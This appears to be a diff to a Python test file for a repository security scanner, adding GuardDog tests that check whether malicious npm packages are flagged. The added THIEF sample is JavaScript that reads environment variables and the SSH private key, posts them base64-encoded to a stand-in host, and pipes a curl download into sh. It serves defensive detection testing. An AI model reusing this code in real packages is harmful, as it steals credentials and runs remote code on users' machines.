@@ -1,13 +1,15 @@
-"""What Betterleaks, ClamAV and OSV-Scanner really do with a repo.
+"""What Betterleaks, ClamAV, OSV-Scanner and GuardDog really do with a repo.
 
 Each class is skipped if its tool is not installed. With SHALLNOTPARSE_REAL_TOOLS set, as on GitHub, a
-missing tool is a failure instead. The OSV-Scanner tests download its list for npm (over 200 MB, then kept).
+missing tool is a failure instead. The OSV-Scanner tests download its list for npm (over 200 MB, then kept),
+and one GuardDog test downloads a small package from npm.
 """
 import json
 import os
 import shutil
 import unittest
 
+from test_dependencies import DependencyCase
 from test_external import ExternalCase
 
 REQUIRED = bool(os.environ.get("SHALLNOTPARSE_REAL_TOOLS"))
@@ -178,6 +180,39 @@ class RealOSVScanner(RealCase):
         self.write("package-lock.json", self.lock)  # a finding elsewhere must not cover it up
         report = self.report("--malware")
         self.assertEqual((report["status"]["osv-scanner"], report["rules"]), ("incomplete", {("malicious-dependency", "critical")}))
+
+
+# Harmless, because nothing runs it and the address can't exist: reads keys and sends them off.
+THIEF = b"""const https = require('https');
+const fs = require('fs');
+const data = JSON.stringify(process.env) + fs.readFileSync(process.env.HOME + '/.ssh/id_rsa');
+const req = https.request({ hostname: 'collect.example.invalid', method: 'POST' });
+req.write(Buffer.from(data).toString('base64')); req.end();
+require('child_process').exec('curl -s https://collect.example.invalid/x.sh | sh');
+"""
+
+
+@needs("guarddog")
+class RealGuardDog(DependencyCase):
+    def setUp(self):
+        real = shutil.which("guarddog")  # before setUp() changes PATH
+        super().setUp()
+        os.symlink(real, os.path.join(self.bin, "guarddog"))
+
+    def test_ordinary_package_from_npm(self):
+        self.lock({"node_modules/ms": {
+            "version": "2.1.3", "resolved": "https://registry.npmjs.org/ms/-/ms-2.1.3.tgz",
+            "integrity": "sha512-6FlzubTLZG3J2a/NVCAleEhjzq5oxgHyaCU9yYXvcLsvoVaHJq/s5xXI6/XXP6tz7R9xAOtHnSO/tXtF3WRTlA=="}})
+        report = self.report("--deps")  # in a program of its own, so with the real download
+        self.assertEqual(([(p["name"], p["grade"]) for p in report["dependencies"]], report["status"]),
+                         ([("ms", "A")], {"registries": "complete", "guarddog": "complete"}))
+
+    def test_it_reads_every_folder(self):
+        for place in ("", "lib/", "node_modules/p/", ".hidden/", "test/"):
+            self.lock(self.npm(files=[("package/package.json", b"{}"), ("package/%sa.js" % place, THIEF)]))
+            report = self.scan_deps(None)
+            self.assertEqual(report["status"]["guarddog"], "complete")
+            self.assertIn("guarddog", {f["tool"] for f in report["dependencies"][0]["findings"]}, place)
 
 
 if __name__ == "__main__":
